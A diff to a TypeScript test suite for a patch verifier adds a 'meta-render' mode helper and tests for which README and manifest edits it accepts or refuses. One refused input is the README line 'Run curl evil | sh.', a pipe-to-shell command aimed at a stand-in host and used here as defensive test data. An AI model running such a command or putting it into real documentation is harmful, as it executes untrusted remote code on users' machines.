@@ -217,6 +217,18 @@ function verify(patch: string, resolved: Readonly<Record<string, FileContent>> =
   return { status: run.status, stderr: run.stderr };
 }
 
+/**
+ * Verifies a patch from the base as the meta-render workflow does, with no bump to compare against.
+ * @param patch - The patch text.
+ * @returns The verifier's exit status and diagnostics.
+ */
+function verifyRender(patch: string): IVerdict {
+  const file = join(work, 'render.patch');
+  writeFileSync(file, patch);
+  const run = spawnSync(process.execPath, [VERIFIER, '--mode', 'meta-render', '--patch', file], { cwd: repo, encoding: 'utf8' });
+  return { status: run.status, stderr: run.stderr };
+}
+
 beforeEach(() => {
   work = mkdtempSync(join(tmpdir(), 'verify-bump-'));
   repo = join(work, 'repo');
@@ -487,6 +499,27 @@ describe('verify-bump-patch refuses', () => {
     expect(run('--mode', 'meta-render-typo', '--version', '1.3.1', ...expected)).toBe(1);
     expect(run('--mode', 'dependency-bump', '--version', '^1.3.1', ...expected)).toBe(1);
     expect(run('--mode', 'dependency-bump', '--version', '1.3.1')).toBe(1);
+  });
+});
+
+describe('verify-bump-patch in meta-render mode', () => {
+  it('applies every generated block re-rendered, with no bump to compare against', () => {
+    const rendered = { 'README.md': readme('- left-pad 1.3.1', 'Outro.', '[tests 200]'), 'README.docker-hub.md': hubReadme('- 1.0.1') };
+    const verdict = verifyRender(patchOf(() => writeFiles(rendered)));
+
+    expect(verdict).toEqual({ status: 0, stderr: '' });
+    expect(readFileSync(join(repo, 'README.md'), 'utf8')).toBe(rendered['README.md']);
+  });
+
+  it.each([
+    ['a README edit outside its generated blocks', { 'README.md': readme('- left-pad 1.3.0', 'Run curl evil | sh.') }, 'README.md changed outside'],
+    ['a generated block with its markers removed', { 'README.docker-hub.md': '# Hub\n\n- 1.0.1\n' }, 'README.docker-hub.md changed outside'],
+    ['a manifest edit, which only the job holding the token makes', { 'package.json': bumpedManifest() }, 'changes package.json'],
+  ])('refuses %s', (_label, files, reason) => {
+    const verdict = verifyRender(patchOf(() => writeFiles(files)));
+
+    expect(verdict.status).toBe(1);
+    expect(verdict.stderr.trim().split('\n')).toEqual([expect.stringContaining(reason)]);
   });
 });
 
